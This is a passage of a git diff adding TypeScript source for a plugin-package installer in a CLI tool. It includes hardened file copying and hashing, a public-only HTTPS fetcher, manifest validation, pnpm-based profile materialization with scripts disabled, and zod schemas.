++  signal?: AbortSignal,
++): Promise<void> {
++  const root = await realpath(source);
++  const budget = { files: 0, bytes: 0 };
++  async function visit(from: string, to: string): Promise<void> {
++    signal?.throwIfAborted();
++    const info = await lstat(from);
++    if (info.isSymbolicLink())
++      throw new Error("Local package links require a packed immutable package");
++    if (info.isDirectory()) {
++      await mkdir(to, { recursive: true });
++      for (const name of (await readdir(from)).sort()) {
++        if (name === ".git" || name === "node_modules") continue;
++        await visit(join(from, name), join(to, name));
++      }
++      return;
++    }
++    if (!info.isFile()) throw new Error("Package contains a non-regular file");
++    budget.files += 1;
++    budget.bytes += info.size;
++    if (budget.files > MAX_PACKAGE_FILES || budget.bytes > MAX_PACKAGE_BYTES)
++      throw new Error("Package exceeds installation limits");
++    await copyImmutableFile(from, to, info.mode);
++  }
++  await visit(root, target);
++}
++
++async function copyImmutableFile(from: string, to: string, mode: number): Promise<void> {
++  // 硬链接共享 inode 会让配置候选修改旧授权代码；reflink 共享存储但保持写入隔离，缺失时普通复制。
++  await copyFile(from, to, constants.COPYFILE_FICLONE);
++  await chmod(to, mode & 0o777);
++}
++
++export async function cloneDshRevision(source: string, target: string): Promise<void> {
++  const canonical = await realpath(source);
++  const budget = { files: 0, bytes: 0 };
++  async function visit(from: string, to: string): Promise<void> {
++    const info = await lstat(from);
++    if (info.isSymbolicLink()) {
++      const destination = await realpath(from);
++      inside(canonical, relative(canonical, destination));
++      const link = await readlink(from);
++      const value = isAbsolute(link)
++        ? relative(dirname(to), join(target, relative(canonical, destination)))
++        : link;
++      await symlink(value, to);
++      return;
++    }
++    if (info.isDirectory()) {
++      await mkdir(to, { recursive: true });
++      for (const name of (await readdir(from)).sort())
++        await visit(join(from, name), join(to, name));
++      return;
++    }
++    if (!info.isFile())
++      throw new DshPackageError("DSH_INVALID_METADATA", "Revision contains a non-regular file");
++    budget.files += 1;
++    budget.bytes += info.size;
++    if (budget.files > MAX_PACKAGE_FILES || budget.bytes > MAX_PACKAGE_BYTES)
++      throw new DshPackageError("DSH_INVALID_METADATA", "Revision exceeds copy limits");
++    await copyImmutableFile(from, to, info.mode);
++  }
++  await visit(canonical, target);
++}
++
++export async function hashDirectory(root: string, signal?: AbortSignal): Promise<string> {
++  const canonical = await realpath(root);
++  const hash = createHash("sha256");
++  const budget = { files: 0, bytes: 0 };
++  async function visit(path: string): Promise<void> {
++    signal?.throwIfAborted();
++    const info = await lstat(path);
++    const name = relative(canonical, path).split(sep).join("/");
++    if (info.isSymbolicLink()) {
++      const destination = await realpath(path);
++      inside(canonical, relative(canonical, destination));
++      hash.update(`link\0${name}\0${await readlink(path)}\0`);
++      return;
++    }
++    if (info.isDirectory()) {
++      // 插件可导入任意扩展名；不能按 .tmp 等文件名猜测并排除可执行内容。
++      for (const child of (await readdir(path)).sort()) await visit(join(path, child));
++      return;
++    }
++    if (!info.isFile()) throw new Error("Installation contains a non-regular file");
++    budget.files += 1;
++    budget.bytes += info.size;
++    if (budget.files > MAX_PACKAGE_FILES || budget.bytes > MAX_PACKAGE_BYTES)
++      throw new Error("Installation exceeds integrity limits");
++    hash.update(`file\0${name}\0${info.size}\0${info.mode & 0o111}\0`);
++    for await (const chunk of createReadStream(path)) {
++      signal?.throwIfAborted();
++      hash.update(chunk as Buffer);
++    }
++    hash.update("\0");
++  }
++  await visit(canonical);
++  return hash.digest("hex");
++}
+diff --git a/apps/zcode-cli/packages/adapters/src/dsh-plugins/https.ts b/apps/zcode-cli/packages/adapters/src/dsh-plugins/https.ts
+new file mode 100644
+index 00000000..a62bab42
+--- /dev/null
++++ b/apps/zcode-cli/packages/adapters/src/dsh-plugins/https.ts
+@@ -0,0 +1,68 @@
++import { createNodeHttpClientAdapter } from "@zcode/adapters/http";
++import type { HttpClientPort } from "@zcode/contracts";
++import type { DshHttpsRequest } from "./contract.js";
++import { DshPackageError } from "./errors.js";
++
++export function dshPublicHttpsUrl(input: string): string {
++  try {
++    const url = new URL(input);
++    if (
++      url.protocol !== "https:" ||
++      url.username ||
++      url.password ||
++      url.hash ||
++      url.hostname === "localhost" ||
++      url.hostname.endsWith(".localhost") ||
++      /^(?:127\.|10\.|192\.168\.|169\.254\.|0\.|\[)/.test(url.hostname) ||
++      /^172\.(?:1[6-9]|2\d|3[01])\./.test(url.hostname)
++    )
++      throw new Error("Not public HTTPS");
++    return url.href;
++  } catch (error) {
++    throw new DshPackageError(
++      "DSH_INVALID_SOURCE",
++      "Source requires a public credential-free HTTPS URL",
++      { cause: error },
++    );
++  }
++}
++
++export interface DshHttpsRequestOptions {
++  httpClient?: HttpClientPort;
++}
++
++export function createDshHttpsRequest(options: DshHttpsRequestOptions = {}): DshHttpsRequest {
++  // 文本 IP 黑名单无法识别私有 DNS 或重绑定；复用在预检和建连两次验证地址的公网端口。
++  const http = options.httpClient ?? createNodeHttpClientAdapter({ env: {} });
++  return {
++    async request(input, requestOptions) {
++      const url = dshPublicHttpsUrl(input);
++      try {
++        const response = await http.request(
++          {
++            url,
++            egressPolicy: "public",
++            redirect: "manual",
++            timeoutMs: requestOptions.timeoutMs,
++            maxResponseBytes: requestOptions.maxBytes,
++            headers: { accept: "application/json, application/octet-stream" },
++          },
++          { signal: requestOptions.signal },
++        );
++        if (response.status < 200 || response.status >= 300)
++          throw new Error("HTTP source request failed or attempted redirection");
++        if (response.body.byteLength > requestOptions.maxBytes)
++          throw new Error("HTTP source exceeds byte limit");
++        return { bytes: response.body };
++      } catch (error) {
++        throw new DshPackageError(
++          "DSH_HTTP_FAILED",
++          requestOptions.signal?.aborted
++            ? "HTTPS source request cancelled or timed out"
++            : "HTTPS source request failed",
++          { cause: error },
++        );
++      }
++    },
++  };
++}
+diff --git a/apps/zcode-cli/packages/adapters/src/dsh-plugins/index.ts b/apps/zcode-cli/packages/adapters/src/dsh-plugins/index.ts
+new file mode 100644
+index 00000000..3a521860
+--- /dev/null
++++ b/apps/zcode-cli/packages/adapters/src/dsh-plugins/index.ts
+@@ -0,0 +1,18 @@
++export type * from "./contract.js";
++export { parseDshManifest } from "./manifest.js";
++export { parseDshSource, normalizeDshSource, requireImmutableDshSource } from "./source.js";
++export { parseDshCatalog } from "./catalog.js";
++export { createDshPackageStore, dshWorkspaceKey, type DshPackageStoreOptions } from "./store.js";
++export { createDshCatalogStore, type DshCatalogStoreOptions } from "./catalog-store.js";
++export { createDshPackageCommand, type DshPackageCommandOptions } from "./command.js";
++export { createDshHttpsRequest, type DshHttpsRequestOptions } from "./https.js";
++export { DshPackageError, type DshPackageErrorCode } from "./errors.js";
++export { DSH_HOST_OVERLAY_FILENAME } from "./materialize.js";
++export {
++  dshDataSchema,
++  dshDomainGrantSchema,
++  dshDomainRecordSchema,
++  dshPreparedRevisionSchema,
++  dshPackageSourceSchema,
++  dshWorkspaceScopeSchema,
++} from "./schemas.js";
+diff --git a/apps/zcode-cli/packages/adapters/src/dsh-plugins/manifest.ts b/apps/zcode-cli/packages/adapters/src/dsh-plugins/manifest.ts
+new file mode 100644
+index 00000000..b1cf84ce
+--- /dev/null
++++ b/apps/zcode-cli/packages/adapters/src/dsh-plugins/manifest.ts
+@@ -0,0 +1,139 @@
++import { posix, win32 } from "node:path";
++import semver from "semver";
++import type { DshData, DshPackageManifest } from "./contract.js";
++import { DSH_PACKAGE_NAME, hasDshControlCharacters } from "./source.js";
++
++export function objectValue(value: unknown, label: string): Record<string, unknown> {
++  if (!value || typeof value !== "object" || Array.isArray(value))
++    throw new Error(`${label} must be an object`);
++  return value as Record<string, unknown>;
++}
++
++export function stringValue(value: unknown): string | undefined {
++  return typeof value === "string" && value.trim() ? value : undefined;
++}
++
++function strings(value: unknown, label: string): string[] {
++  if (value === undefined) return [];
++  if (!Array.isArray(value) || value.some((item) => typeof item !== "string" || !item.trim())) {
++    throw new Error(`${label} must be a string array`);
++  }
++  return value as string[];
++}
++
++function stringRecord(value: unknown, label: string): Record<string, string> {
++  if (value === undefined) return {};
++  const record = objectValue(value, label);
++  if (Object.values(record).some((item) => typeof item !== "string"))
++    throw new Error(`${label} values must be strings`);
++  return record as Record<string, string>;
++}
++
++function packagePath(value: string, label: string): string {
++  const normalized = value.replaceAll("\\", "/");
++  if (
++    !normalized ||
++    posix.isAbsolute(normalized) ||
++    win32.isAbsolute(value) ||
++    normalized.split("/").includes("..") ||
++    hasDshControlCharacters(value) ||
++    /^[a-z][a-z\d+.-]*:/i.test(value)
++  ) {
++    throw new Error(`${label} escapes its package`);
++  }
++  return value;
++}
++
++function exportTarget(value: unknown): string | undefined {
++  if (typeof value === "string") return value;
++  if (!value || typeof value !== "object" || Array.isArray(value)) return undefined;
++  const record = value as Record<string, unknown>;
++  return exportTarget(record.import) ?? exportTarget(record.node) ?? exportTarget(record.default);
++}
++
++function validateJson(value: unknown, depth = 0): asserts value is DshData {
++  if (depth > 64) throw new Error("DSH metadata nesting exceeds the supported limit");
++  if (value === null || typeof value === "string" || typeof value === "boolean") return;
++  if (typeof value === "number" && Number.isFinite(value)) return;
++  if (Array.isArray(value)) {
++    for (const child of value) validateJson(child, depth + 1);
++    return;
++  }
++  const record = objectValue(value, "DSH metadata");
++  for (const [key, child] of Object.entries(record)) {
++    if (["__proto__", "constructor", "prototype"].includes(key))
++      throw new Error("Unsafe metadata key");
++    validateJson(child, depth + 1);
++  }
++}
++
++export function parseDshManifest(value: unknown): DshPackageManifest {
++  const raw = objectValue(value, "DSH package.json");
++  validateJson(raw);
++  const name = stringValue(raw.name);
++  const version = stringValue(raw.version);
++  if (!name || !DSH_PACKAGE_NAME.test(name) || name.length > 214)
++    throw new Error("Invalid DSH package name");
++  if (!version || !semver.valid(version))
++    throw new Error("DSH packages require an exact semantic version");
++  const dsh = raw.dsh === undefined ? {} : objectValue(raw.dsh, "dsh");
++  const bundle = dsh.bundle === undefined ? undefined : objectValue(dsh.bundle, "dsh.bundle");
++  const profile = dsh.profile === undefined ? undefined : objectValue(dsh.profile, "dsh.profile");
++  if (dsh.client !== undefined) {
++    const client = objectValue(dsh.client, "dsh.client");
++    strings(client.inject, "dsh.client.inject");
++    strings(client.external, "dsh.client.external");
++    if (
++      client.platform !== undefined &&
++      !["web", "desktop", "node"].includes(String(client.platform))
++    ) {
++      throw new Error("Unsupported dsh.client.platform");
++    }
++  }
++  const declaredPatches = typeof bundle?.patch === "string" ? [bundle.patch] : bundle?.patch;
++  if (bundle && declaredPatches === undefined) throw new Error("dsh.bundle.patch is required");
++  const bundlePatches = strings(declaredPatches, "dsh.bundle.patch").map((path) =>
++    packagePath(path, "bundle patch"),
++  );
++  const profileBundles = strings(profile?.bundles, "dsh.profile.bundles");
++  if (profileBundles.some((item) => !DSH_PACKAGE_NAME.test(item)))
++    throw new Error("Invalid profile bundle name");
++  const exports =
++    raw.exports && typeof raw.exports === "object" && !Array.isArray(raw.exports)
++      ? (raw.exports as Record<string, unknown>)
++      : undefined;
++  const entry = exportTarget(exports?.["."] ?? raw.exports) ?? stringValue(raw.main);
++  const clientEntry = exportTarget(exports?.["./client"]);
++  if (entry) packagePath(entry, "plugin entry");
++  if (clientEntry) packagePath(clientEntry, "client entry");
++  if (!entry && !clientEntry && !bundle && !profile)
++    throw new Error("Package declares no native entry, client, Bundle or Profile");
++  const author =
++    stringValue(raw.author) ??
++    (raw.author && typeof raw.author === "object"
++      ? stringValue((raw.author as Record<string, unknown>).name)
++      : undefined);
++  const repository =
++    stringValue(raw.repository) ??
++    (raw.repository && typeof raw.repository === "object"
++      ? stringValue((raw.repository as Record<string, unknown>).url)
++      : undefined);
++  return {
++    name,
++    version,
++    ...(stringValue(raw.description) ? { description: stringValue(raw.description) } : {}),
++    ...(author ? { author } : {}),
++    ...(stringValue(raw.license) ? { license: stringValue(raw.license) } : {}),
++    ...(repository ? { repository } : {}),
++    ...(stringValue(raw.homepage) ? { homepage: stringValue(raw.homepage) } : {}),
++    ...(entry ? { entry } : {}),
++    ...(clientEntry ? { clientEntry } : {}),
++    bundlePatches,
++    profileBundles,
++    dependencies: stringRecord(raw.dependencies, "dependencies"),
++    peerDependencies: stringRecord(raw.peerDependencies, "peerDependencies"),
++    engines: stringRecord(raw.engines, "engines"),
++    scripts: stringRecord(raw.scripts, "scripts"),
++    raw: structuredClone(raw) as Record<string, DshData>,
++  };
++}
+diff --git a/apps/zcode-cli/packages/adapters/src/dsh-plugins/materialize.ts b/apps/zcode-cli/packages/adapters/src/dsh-plugins/materialize.ts
+new file mode 100644
+index 00000000..896c9ca2
+--- /dev/null
++++ b/apps/zcode-cli/packages/adapters/src/dsh-plugins/materialize.ts
+@@ -0,0 +1,390 @@
++import { createHash } from "node:crypto";
++import { createRequire } from "node:module";
++import { mkdir, readFile, readdir, realpath, rm, stat, writeFile } from "node:fs/promises";
++import { basename, join, relative } from "node:path";
++import semver from "semver";
++import type {
++  DshData,
++  DshHttpsRequest,
++  DshPackageCommand,
++  DshPackageManifest,
++  DshPackageSource,
++  DshPrepareInstallation,
++} from "./contract.js";
++import { copyPackage, inside, readJson, writeJson } from "./files.js";
++import { objectValue, parseDshManifest } from "./manifest.js";
++import { DSH_PACKAGE_NAME } from "./source.js";
++import { DshPackageError } from "./errors.js";
++import { createDshHttpsRequest, dshPublicHttpsUrl } from "./https.js";
++
++export const DSH_HOST_OVERLAY_FILENAME = ".xbuild-host-overlay.json";
++
++export interface MaterializeOptions {
++  source: DshPackageSource;
++  profileDirectory: string;
++  input: DshPrepareInstallation;
++  packageCommand?: DshPackageCommand;
++  httpsRequest?: DshHttpsRequest;
++  runtimeVersions: Readonly<Record<string, string>>;
++  runtimeDependencyRoot?: string;
++}
++
++export async function materializeDshProfile(options: MaterializeOptions): Promise<{
++  manifest: DshPackageManifest;
++  dependencyInventory: Array<{ name: string; version: string; integrity?: string }>;
++}> {
++  const { source, profileDirectory, input, runtimeVersions, packageCommand } = options;
++  await mkdir(profileDirectory, { recursive: true });
++  await writeJson(join(profileDirectory, "package.json"), {
++    name: "xbuild-dsh-domain",
++    version: "0.0.0",
++    private: true,
++    type: "module",
++  });
++  let packageName: string;
++  if (source.kind === "directory") {
++    const candidate = parseDshManifest(await readJson(join(source.path, "package.json")));
++    packageName = candidate.name;
++    const destination = inside(join(profileDirectory, "node_modules"), packageName);
++    await copyPackage(source.path, destination, input.signal);
++    const dependencies = Object.entries(candidate.dependencies);
++    const optionalDependencies =
++      candidate.raw.optionalDependencies === undefined
++        ? {}
++        : objectValue(candidate.raw.optionalDependencies, "optionalDependencies");
++    if (Object.values(optionalDependencies).some((value) => typeof value !== "string"))
++      throw new Error("optionalDependencies values must be strings");
++    if (dependencies.length || Object.keys(optionalDependencies).length) {
++      if (!packageCommand)
++        throw new Error("Package dependencies require the embedded package manager");
++      await writeJson(join(profileDirectory, "package.json"), {
++        name: "xbuild-dsh-domain",
++        version: "0.0.0",
++        private: true,
++        type: "module",
++        dependencies: Object.fromEntries(dependencies),
++        // 本地副本不携带 node_modules；保留原始 optional 声明，交给 pnpm 处理平台和可选失败语义。
++        ...(candidate.raw.optionalDependencies === undefined ? {} : { optionalDependencies }),
++      });
++      await install(packageCommand, [], profileDirectory, input.signal);
++      await copyPackage(source.path, destination, input.signal);
++    }
++  } else {
++    if (!packageCommand)
++      throw new DshPackageError(
++        "DSH_INSTALL_FAILED",
++        "Package source requires the embedded package manager",
++      );
++    if (source.kind === "https") {
++      const response = await (options.httpsRequest ?? createDshHttpsRequest()).request(
++        dshPublicHttpsUrl(source.spec),
++        { signal: input.signal, maxBytes: 128 * 1024 * 1024, timeoutMs: 120000 },
++      );
++      if (response.bytes.byteLength > 128 * 1024 * 1024)
++        throw new DshPackageError("DSH_HTTP_FAILED", "Package archive exceeds byte limit");
++      const [algorithm, expected] = source.integrity!.split("-");
++      if (
++        !algorithm ||
++        createHash(algorithm).update(response.bytes).digest("base64") !== expected
++      ) {
++        throw new DshPackageError(
++          "DSH_INTEGRITY_MISMATCH",
++          "HTTPS package archive integrity mismatch",
++        );
++      }
++      const archive = join(profileDirectory, ".xbuild-source.tgz");
++      try {
++        await writeFile(archive, response.bytes, { flag: "wx", mode: 0o600 });
++        await install(packageCommand, [`file:${archive}`], profileDirectory, input.signal);
++      } finally {
++        await rm(archive, { force: true });
++      }
++    } else {
++      await install(packageCommand, [source.spec], profileDirectory, input.signal);
++    }
++    const installed = objectValue(
++      await readJson(join(profileDirectory, "package.json")),
++      "installed profile",
++    );
++    const dependencies = objectValue(installed.dependencies, "installed dependencies");
++    const names = Object.keys(dependencies);
++    if (source.kind === "npm") {
++      packageName = source.packageName;
++      if (names.length !== 1 || names[0] !== packageName)
++        throw new Error("Package manager installed an unexpected package");
++    } else {
++      if (names.length !== 1 || !names[0])
++        throw new Error("Package source must install exactly one original package");
++      packageName = names[0];
++    }
++  }
++  if (!DSH_PACKAGE_NAME.test(packageName)) throw new Error("Invalid installed package identity");
++  const packageDirectory = inside(join(profileDirectory, "node_modules"), packageName);
++  const manifest = parseDshManifest(await readJson(join(packageDirectory, "package.json")));
++  if (manifest.name !== packageName)
++    throw new Error("Installed package identity does not match its declared name");
++  if (source.kind === "npm") {
++    const declaredVersion = source.spec.slice(source.packageName.length + 1);
++    if (semver.valid(declaredVersion) && manifest.version !== declaredVersion)
++      throw new DshPackageError(
++        "DSH_INSTALL_FAILED",
++        "Installed npm version differs from exact source",
++      );
++  }
++  await validatePackageFiles(packageDirectory, manifest);
++  const inventory = await collectDependencies(profileDirectory);
++  checkVersions(manifest, runtimeVersions);
++  for (const item of inventory) {
++    const expectedRuntime = runtimeVersions[item.name];
++    // 嵌套副本同样参与 Node 解析；不能只验证最外层 peer 后混用另一个 Cordis/DSH ABI。
++    if (expectedRuntime && expectedRuntime !== item.version) {
++      throw new Error(
++        `Conflicting native runtime version: ${item.name}@${item.version}, expected ${expectedRuntime}`,
++      );
++    }
++    const raw = objectValue(await readJson(join(item.path, "package.json")), "dependency manifest");
++    const peers =
++      raw.peerDependencies && typeof raw.peerDependencies === "object"
++        ? (raw.peerDependencies as Record<string, string>)
++        : {};
++    await checkPeerVersions({
++      name: String(raw.name),
++      peers,
++      packageDirectory: item.path,
++      profileDirectory,
++      runtimeVersions,
++      runtimeDependencyRoot: options.runtimeDependencyRoot,
++      meta: raw.peerDependenciesMeta,
++    });
++  }
++  const baseBundles = input.baseBundles ?? [];
++  if (baseBundles.some((name) => !DSH_PACKAGE_NAME.test(name)))
++    throw new Error("Invalid base Bundle identity");
++  const profile = objectValue(await readJson(join(profileDirectory, "package.json")), "profile");
++  const originalDependencies =
++    profile.dependencies && typeof profile.dependencies === "object"
++      ? (profile.dependencies as Record<string, string>)
++      : {};
++  const bundles = [
++    ...baseBundles,
++    ...manifest.profileBundles,
++    ...(manifest.bundlePatches.length ? [manifest.name] : []),
++  ];
++  const originalDsh =
++    manifest.raw.dsh && typeof manifest.raw.dsh === "object" && !Array.isArray(manifest.raw.dsh)
++      ? objectValue(manifest.raw.dsh, "original dsh metadata")
++      : {};
++  const originalProfile = originalDsh.profile
++    ? objectValue(originalDsh.profile, "original Profile metadata")
++    : {};
++  await writeJson(join(profileDirectory, "package.json"), {
++    ...profile,
++    dependencies: { ...originalDependencies, [manifest.name]: manifest.version },
++    dsh: { ...originalDsh, profile: { ...originalProfile, bundles } },
++  });
++  let patches: DshData[] = [];
++  if (manifest.entry && !manifest.bundlePatches.length && !manifest.profileBundles.length) {
++    patches = [
++      {
++        insert: [
++          {
++            id: `plugin-${createHash("sha256").update(manifest.name).digest("hex").slice(0, 16)}`,
++            name: manifest.name,
++          },
++        ],
++      },
++    ];
++  }
++  if (originalDsh.profile) {
++    const sourcePatch = join(packageDirectory, "cordis.patch.yml");
++    try {
++      const content = await readFile(sourcePatch, "utf8");
++      await writeFile(join(profileDirectory, "cordis.patch.yml"), content, { mode: 0o600 });
++    } catch (error) {
++      if ((error as NodeJS.ErrnoException).code !== "ENOENT") throw error;
++    }
++    if (input.configPatches?.length)
++      await writeJson(join(profileDirectory, DSH_HOST_OVERLAY_FILENAME), input.configPatches);
++  } else {
++    patches.push(...(input.configPatches ?? []));
++    await writeJson(join(profileDirectory, "cordis.patch.yml"), patches);
++  }
++  return {
++    manifest,
++    dependencyInventory: inventory.map(({ name, version }) => ({
++      name,
++      version,
++      ...(source.kind === "https" && name === packageName ? { integrity: source.integrity } : {}),
++    })),
++  };
++}
++
++async function install(
++  command: DshPackageCommand,
++  sources: string[],
++  cwd: string,
++  signal?: AbortSignal,
++): Promise<void> {
++  const args = sources.length ? ["add", "--save-exact"] : ["install"];
++  args.push(
++    "--ignore-scripts",
++    "--config.auto-install-peers=false",
++    "--config.strict-peer-dependencies=false",
++    "--config.node-linker=hoisted",
++    "--config.manage-package-manager-versions=false",
++    "--config.verify-store-integrity=true",
++    "--ignore-workspace",
++    "--",
++    ...sources,
++  );
++  const result = await command.run(args, { cwd, signal });
++  if (result.exitCode !== 0)
++    throw new DshPackageError(
++      "DSH_INSTALL_FAILED",
++      `DSH package installation failed (${result.exitCode})`,
++    );
++}
++
++async function resolvedPackageVersion(
++  dependency: string,
++  packageDirectory: string,
++  profileDirectory?: string,
++): Promise<string | undefined> {
++  if (!DSH_PACKAGE_NAME.test(dependency)) throw new Error("Invalid peer dependency identity");
++  const canonicalProfile = profileDirectory ? await realpath(profileDirectory) : undefined;
++  // 使用 Node 自身的有序搜索目录，避免 package.json exports 限制把真实 ESM 包误判为不存在。
++  const paths =
++    createRequire(join(packageDirectory, "package.json")).resolve.paths(dependency) ?? [];
++  for (const modules of paths) {
++    if (canonicalProfile) {
++      try {
++        inside(canonicalProfile, relative(canonicalProfile, modules));
++      } catch {
++        continue;
++      }
++    }
++    const directory = join(modules, dependency);
++    let canonical: string;
++    try {
++      canonical = await realpath(directory);
++    } catch (error) {
++      if ((error as NodeJS.ErrnoException).code === "ENOENT") continue;
++      throw error;
++    }
++    if (canonicalProfile) inside(canonicalProfile, relative(canonicalProfile, canonical));
++    const raw = objectValue(await readJson(join(canonical, "package.json")), "resolved peer");
++    if (raw.name !== dependency || typeof raw.version !== "string" || !semver.valid(raw.version))
++      throw new Error(`Invalid resolved peer identity: ${dependency}`);
++    return raw.version;
++  }
++  return undefined;
++}
++
++async function checkPeerVersions(options: {
++  name: string;
++  peers: Record<string, string>;
++  packageDirectory: string;
++  profileDirectory: string;
++  runtimeVersions: Readonly<Record<string, string>>;
++  runtimeDependencyRoot?: string;
++  meta?: unknown;
++}): Promise<void> {
++  const { name, peers, meta } = options;
++  for (const [dependency, range] of Object.entries(peers)) {
++    const optional =
++      meta &&
++      typeof meta === "object" &&
++      (meta as Record<string, { optional?: boolean }>)[dependency]?.optional === true;
++    // 同名嵌套依赖只对其真实 Node 搜索路径可见；不能由全局 inventory 覆盖其他包的 peer。
++    let installed = await resolvedPackageVersion(
++      dependency,
++      options.packageDirectory,
++      options.profileDirectory,
++    );
++    const expectedRuntime = options.runtimeVersions[dependency];
++    if (!installed && expectedRuntime && options.runtimeDependencyRoot) {
++      installed = await resolvedPackageVersion(dependency, options.runtimeDependencyRoot);
++      if (installed && installed !== expectedRuntime)
++        throw new Error(
++          `Conflicting runtime fallback version: ${dependency}@${installed}, expected ${expectedRuntime}`,
++        );
++    }
++    if (!installed && optional) continue;
++    if (!installed || !semver.satisfies(installed, range, { includePrerelease: true }))
++      throw new Error(
++        `Unsatisfied peer version: ${name} requires ${dependency}@${range}, found ${installed ?? "missing"}`,
++      );
++  }
++}
++
++function checkVersions(
++  manifest: DshPackageManifest,
++  versions: Readonly<Record<string, string>>,
++): void {
++  for (const [name, range] of Object.entries(manifest.engines)) {
++    const actual =
++      name === "node"
++        ? process.versions.node
++        : name === "dsh"
++          ? versions["@deepseek-ai/dsh"]
++          : undefined;
++    if (actual && !semver.satisfies(actual, range, { includePrerelease: true }))
++      throw new Error(`Unsupported ${name} version: ${actual} does not satisfy ${range}`);
++  }
++}
++
++async function validatePackageFiles(root: string, manifest: DshPackageManifest): Promise<void> {
++  const canonical = await realpath(root);
++  for (const path of [manifest.entry, manifest.clientEntry, ...manifest.bundlePatches].filter(
++    (path): path is string => Boolean(path),
++  )) {
++    const file = inside(root, path);
++    const resolved = await realpath(file);
++    inside(canonical, relative(canonical, resolved));
++    if (!(await stat(resolved)).isFile()) throw new Error(`Missing published artifact: ${path}`);
++  }
++}
++
++async function collectDependencies(
++  profile: string,
++): Promise<Array<{ name: string; version: string; path: string }>> {
++  const canonical = await realpath(profile);
++  const results: Array<{ name: string; version: string; path: string }> = [];
++  const visited = new Set<string>();
++  async function scan(modules: string): Promise<void> {
++    let entries;
++    try {
++      entries = await readdir(modules, { withFileTypes: true });
++    } catch (error) {
++      if ((error as NodeJS.ErrnoException).code === "ENOENT") return;
++      throw error;
++    }
++    for (const entry of entries) {
++      if (entry.name.startsWith(".")) continue;
++      const candidates = entry.name.startsWith("@")
++        ? (await readdir(join(modules, entry.name))).map((name) => join(modules, entry.name, name))
++        : [join(modules, entry.name)];
++      for (const directory of candidates) {
++        const path = await realpath(directory);
++        inside(canonical, relative(canonical, path));
++        if (visited.has(path)) continue;
++        visited.add(path);
++        if (visited.size > 20_000) throw new Error("Package dependency inventory exceeds limits");
++        const raw = objectValue(await readJson(join(path, "package.json")), "dependency");
++        if (
++          typeof raw.name !== "string" ||
++          typeof raw.version !== "string" ||
++          !semver.valid(raw.version)
++        ) {
++          throw new Error(`Invalid dependency identity: ${basename(directory)}`);
++        }
++        results.push({ name: raw.name, version: raw.version, path });
++        await scan(join(path, "node_modules"));
++      }
++    }
++  }
++  await scan(join(profile, "node_modules"));
++  return results.sort(
++    (a, b) => a.name.localeCompare(b.name, "en-US") || a.path.localeCompare(b.path, "en-US"),
++  );
++}
+diff --git a/apps/zcode-cli/packages/adapters/src/dsh-plugins/module.ts b/apps/zcode-cli/packages/adapters/src/dsh-plugins/module.ts
+new file mode 100644
+index 00000000..6be044ca
+--- /dev/null
++++ b/apps/zcode-cli/packages/adapters/src/dsh-plugins/module.ts
+@@ -0,0 +1,10 @@
++/**
++ * cli-dsh-packages 模块清单（architecture-governance managed 模块）。
++ * 层：adapters。修改 requires 时同步更新 architecture-policy.yaml（检查器会校验两者一致）。
++ */
++export const cliDshPackagesModule = {
++  id: "cli-dsh-packages",
++  requires: ["zcode-cli"],
++  provides: ["cli-dsh-packages"],
++  publicEntrypoints: ["index.ts", "contract.ts"],
++} as const;
+diff --git a/apps/zcode-cli/packages/adapters/src/dsh-plugins/schemas.ts b/apps/zcode-cli/packages/adapters/src/dsh-plugins/schemas.ts
+new file mode 100644
+index 00000000..3b994344
+--- /dev/null
++++ b/apps/zcode-cli/packages/adapters/src/dsh-plugins/schemas.ts
+@@ -0,0 +1,183 @@
++import { isAbsolute } from "node:path";
++import semver from "semver";
++import { z } from "zod";
++import type { DshData, DshDomainGrant, DshDomainRecord, DshPreparedRevision } from "./contract.js";
++import { DshPackageError } from "./errors.js";
++import { parseDshManifest } from "./manifest.js";
++import { DSH_PACKAGE_NAME, hasDshControlCharacters, normalizeDshSource } from "./source.js";
++
++const text = z
++  .string()
++  .min(1)
++  .max(4096)
++  .refine((value) => !hasDshControlCharacters(value));
++const identifier = z.string().regex(/^[a-z0-9][a-z0-9_-]{0,127}$/i);
++const digest = z.string().regex(/^[a-f0-9]{64}$/);
++const absolute = text.refine(isAbsolute);
++const date = z.iso.datetime();
++const originalText = z.string().refine((value) => Boolean(value.trim()));
++function boundedJson(value: unknown): value is DshData {
++  const pending: Array<{ value: unknown; depth: number }> = [{ value, depth: 0 }];
++  let count = 0;
++  while (pending.length) {
++    const item = pending.pop()!;
++    if (++count > 100000 || item.depth > 64) return false;
++    const child = item.value;
++    if (child === null || typeof child === "string" || typeof child === "boolean") continue;
++    if (typeof child === "number") {
++      if (!Number.isFinite(child)) return false;
++      continue;
++    }
++    if (Array.isArray(child)) {
++      // 展开超宽数组会先触发 JS 参数数量上限；预算检查必须先于逐项入队。
++      if (count + pending.length + child.length > 100000) return false;
++      for (const value of child) pending.push({ value, depth: item.depth + 1 });
++      continue;
++    }
++    if (
++      !child ||
++      typeof child !== "object" ||
++      ![Object.prototype, null].includes(Object.getPrototypeOf(child))
++    )
++      return false;
++    for (const [key, value] of Object.entries(child)) {
++      if (["__proto__", "constructor", "prototype"].includes(key)) return false;
++      if (count + pending.length >= 100000) return false;
++      pending.push({ value, depth: item.depth + 1 });
++    }
++  }
++  return true;
++}
++// 递归 schema 会在恶意深层配置上耗尽调用栈；先用有界迭代校验，再接受 JSON 形状。
++export const dshDataSchema: z.ZodType<DshData> = z.custom<DshData>(boundedJson);
++export const dshWorkspaceScopeSchema = z.strictObject({
++  workspacePath: absolute,
++  workspaceIdentity: text.optional(),
++  remoteSessionId: text.optional(),
++});
++export const dshPackageSourceSchema = z
++  .union([
++    z.strictObject({ kind: z.literal("npm"), spec: text, packageName: text }),
++    z.strictObject({
++      kind: z.literal("github"),
++      spec: text,
++      repository: text,
++      ref: text.optional(),
++    }),
++    z.strictObject({ kind: z.literal("https"), spec: text, integrity: text.optional() }),
++    z.strictObject({ kind: z.literal("directory"), spec: text, path: absolute }),
++  ])
++  .transform((value, ctx) => {
++    try {
++      return normalizeDshSource(value);
++    } catch {
++      ctx.addIssue({ code: "custom", message: "Invalid stored source" });
++      return z.NEVER;
++    }
++  });
++export const dshDomainGrantSchema: z.ZodType<DshDomainGrant> = z.strictObject({
++  revision: identifier,
++  digest,
++  nativeCode: z.literal(true),
++  nativeUi: z.boolean(),
++  executionMode: z.enum(["trusted-process", "sandboxed"]),
++  filesystem: z.enum(["unrestricted", "workspace", "none"]),
++  network: z.boolean(),
++  subprocess: z.boolean(),
++  installationScripts: z.array(text).max(0),
++});
++export const dshRevisionProvenanceSchema = z.strictObject({
++  source: dshPackageSourceSchema,
